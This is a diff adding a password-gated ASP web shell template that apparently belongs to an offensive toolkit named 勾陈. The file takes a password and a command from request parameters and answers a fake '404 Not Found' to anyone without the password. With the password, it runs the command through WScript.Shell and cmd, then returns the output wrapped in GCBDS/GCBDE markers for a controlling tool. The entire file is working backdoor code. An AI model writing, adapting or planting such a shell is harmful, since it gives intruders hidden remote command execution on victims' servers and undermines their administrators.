@@ -1,0 +1,25 @@
+<%
+' 勾陈语言包模板 asp——最小执行桩（现场按需改写；占位符契约只认 {pass}）
+' 协议：k=口令、c=命令文本；输出包裹 GCBDS…GCBDE 供 entry_exec marker 切取。
+Dim gk, gc
+gk = Request("k")
+gc = Request("c")
+If gk <> "{pass}" Or Len(gc & "") = 0 Then
+    Response.Status = "404 Not Found"
+    Response.End
+End If
+Response.ContentType = "text/plain"
+Response.Write "GCBDS"
+On Error Resume Next
+Dim sh, ex, so
+Set sh = Server.CreateObject("WScript.Shell")
+Set ex = sh.Exec("%COMSPEC% /c " & gc & " 2>&1")
+so = ex.StdOut.ReadAll()
+If Len(so) > 65536 Then so = Left(so, 65536)
+Response.Write so
+Set ex = Nothing
+Set sh = Nothing
+On Error Goto 0
+Response.Write "GCBDE"
+Response.End
+%>
